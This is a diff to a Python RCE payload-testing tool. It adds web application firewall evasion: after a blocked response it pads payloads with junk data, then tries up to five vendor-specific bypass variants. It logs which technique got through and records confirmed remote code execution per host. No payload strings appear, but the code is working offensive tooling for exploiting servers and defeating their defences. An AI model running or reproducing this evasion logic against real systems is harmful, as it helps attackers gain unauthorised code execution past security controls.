@@ -13,6 +13,8 @@ import urllib3
 from typing import Optional, Dict, Any, List, Union
 from urllib.parse import urlparse, urljoin
 
+from .waf_bypasses import WAFBypassGenerator
+
 # Suppress SSL warnings
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
@@ -58,11 +60,15 @@ class PayloadTester:
         self.timeout = timeout
         self.researcher = researcher
         self._lock = threading.Lock()
-        
+
+        # WAF bypass generator for vendor-specific bypasses
+        self.waf_bypass_generator = WAFBypassGenerator()
+
         # Stats
         self.rce_confirmed_count = 0
         self.os_fingerprints: Dict[str, Dict[str, Any]] = {}  # host -> OS info
         self.successful_payloads: Dict[str, Dict[str, Any]] = {}  # host -> payload info
+        self.waf_bypass_successes: Dict[str, str] = {}  # host -> bypass technique
     
     def generate_junk_data(self, size: Optional[int] = None) -> str:
         """
@@ -190,7 +196,9 @@ class PayloadTester:
         proxies: Optional[Dict[str, str]] = None,
         verify_ssl: Union[bool, str] = False,
         os_type: str = 'linux',
-        enable_waf_bypass: bool = True
+        enable_waf_bypass: bool = True,
+        waf_type: Optional[str] = None,
+        log_func: Optional[callable] = None
     ) -> Dict[str, Any]:
         """
         Test for RCE vulnerability by sending payloads and checking responses.
@@ -201,6 +209,8 @@ class PayloadTester:
             verify_ssl: SSL verification (bool or path to CA cert)
             os_type: Target OS type ('linux' or 'windows')
             enable_waf_bypass: Whether to attempt WAF bypass with junk data
+            waf_type: Detected WAF type for vendor-specific bypasses
+            log_func: Optional logging function for status messages
 
         Returns:
             Dictionary with RCE test results
@@ -212,6 +222,7 @@ class PayloadTester:
             'os_detected': os_type,
             'response_contains_result': False,
             'callback_triggered': False,
+            'waf_bypass_technique': None,
             'error': None,
             'attempts': []
         }
@@ -274,8 +285,13 @@ class PayloadTester:
 
                     # Try WAF bypass if enabled and initial attempt got blocked
                     if enable_waf_bypass and response and response.status_code in [403, 406, 429]:
+                        # First try generic junk data bypass
+                        if log_func:
+                            log_func(f"[WAF] Blocked ({response.status_code}), trying junk data bypass", "INFO")
+
                         attempt_waf = attempt.copy()
                         attempt_waf['waf_bypass_used'] = True
+                        attempt_waf['bypass_technique'] = 'junk_data'
 
                         # Add junk data to payload
                         waf_payload = self._add_waf_bypass(payload_data)
@@ -294,6 +310,7 @@ class PayloadTester:
                             result['payload_used'] = f"{payload_name}_waf_bypass"
                             result['successful_endpoint'] = endpoint
                             result['response_contains_result'] = True
+                            result['waf_bypass_technique'] = 'junk_data'
                             attempt_waf['success'] = True
                             result['attempts'].append(attempt_waf)
 
@@ -302,12 +319,70 @@ class PayloadTester:
                                 self.successful_payloads[host] = {
                                     'payload': payload_name,
                                     'endpoint': endpoint,
-                                    'waf_bypass': True
+                                    'waf_bypass': True,
+                                    'bypass_technique': 'junk_data'
                                 }
 
                             return result
 
                         result['attempts'].append(attempt_waf)
+
+                        # Try vendor-specific bypasses if WAF type is known
+                        if waf_type and response.status_code in [403, 406, 429]:
+                            if log_func:
+                                log_func(f"[WAF] Trying {waf_type}-specific bypasses", "INFO")
+
+                            vendor_bypasses = self.waf_bypass_generator.get_bypasses_for_waf(
+                                waf_type, payload_data
+                            )
+
+                            for technique_name, bypass_payload in vendor_bypasses[:5]:  # Limit to 5 attempts
+                                attempt_vendor = attempt.copy()
+                                attempt_vendor['waf_bypass_used'] = True
+                                attempt_vendor['bypass_technique'] = technique_name
+
+                                response = self._send_payload(
+                                    test_url,
+                                    bypass_payload,
+                                    proxies=proxies,
+                                    verify_ssl=verify_ssl
+                                )
+
+                                attempt_vendor['status_code'] = response.status_code if response else None
+
+                                if response and self._check_rce_success(response):
+                                    result['rce_confirmed'] = True
+                                    result['payload_used'] = f"{payload_name}_{technique_name}"
+                                    result['successful_endpoint'] = endpoint
+                                    result['response_contains_result'] = True
+                                    result['waf_bypass_technique'] = technique_name
+                                    attempt_vendor['success'] = True
+                                    result['attempts'].append(attempt_vendor)
+
+                                    # Record successful bypass
+                                    self.waf_bypass_generator.record_success(waf_type, technique_name)
+
+                                    with self._lock:
+                                        self.rce_confirmed_count += 1
+                                        self.successful_payloads[host] = {
+                                            'payload': payload_name,
+                                            'endpoint': endpoint,
+                                            'waf_bypass': True,
+                                            'bypass_technique': technique_name,
+                                            'waf_type': waf_type
+                                        }
+                                        self.waf_bypass_successes[host] = technique_name
+
+                                    if log_func:
+                                        log_func(f"[WAF] Bypass successful: {technique_name}", "FOUND")
+
+                                    return result
+
+                                result['attempts'].append(attempt_vendor)
+
+                                # Stop if we get a non-blocked response
+                                if response and response.status_code not in [403, 406, 429]:
+                                    break
                     else:
                         result['attempts'].append(attempt)
 
